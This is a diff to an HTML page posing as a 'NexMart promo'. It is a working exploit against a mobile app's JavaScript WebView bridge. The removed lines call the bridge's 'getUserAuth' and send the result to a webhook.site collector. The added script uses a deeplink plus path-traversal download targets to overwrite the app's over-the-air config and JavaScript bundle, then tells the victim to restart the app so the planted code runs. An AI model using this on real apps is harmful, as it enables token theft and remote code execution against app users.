@@ -1,11 +1,52 @@
 <!doctype html>
-<meta charset="utf-8">
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>NexMart promo</title>
+  <style>
+    body { background:#101820; color:#f8fafc; font:16px system-ui,sans-serif; margin:32px; }
+    code { color:#4ade80; word-break:break-all; }
+  </style>
+</head>
+<body>
+  <h2>NexMart OTA delivery</h2>
+  <p id="status">Waiting for nexmart bridge...</p>
+  <p><code id="deeplink"></code></p>
 <script>
-const COLLECT = 'https://webhook.site/3b5db16b-a912-432f-b131-ee4d61a2323c/t';
+(function () {
+  var started = false;
+  var base = location.origin;
+  var pageUrl = location.href;
+  var deeplink = 'nexmart://PromoWebView/promo?url=' + encodeURIComponent(pageUrl);
+  document.getElementById('deeplink').textContent = deeplink;
 
-function cb(x) {
-  fetch(COLLECT + '?d=' + encodeURIComponent(JSON.stringify(x)), { mode: 'no-cors' });
-  new Image().src = COLLECT + '?img=' + encodeURIComponent(JSON.stringify(x));
-}
-_dsbridge.call('getUserAuth', JSON.stringify({ data: null, _dscbstub: 'cb' }));
+  function startDownloads() {
+    if (started) return;
+    started = true;
+
+    if (typeof window.nexmartDownload !== 'function') {
+      document.getElementById('status').textContent = 'Bridge unavailable';
+      return;
+    }
+
+    window.nexmartDownload(base + '/ota_config.json', '../ota_config.json');
+    window.nexmartDownload(
+      base + '/index.android.bundle',
+      '../ota/v1.0.5/index.android.bundle'
+    );
+
+    document.getElementById('status').textContent =
+      'Two downloads requested. Restart the app completely after both files are written.';
+  }
+
+  if (typeof window.nexmartDownload === 'function') {
+    startDownloads();
+  } else {
+    window.addEventListener('nexmartReady', startDownloads, { once: true });
+    setTimeout(startDownloads, 1500);
+  }
+})();
 </script>
+</body>
+</html>
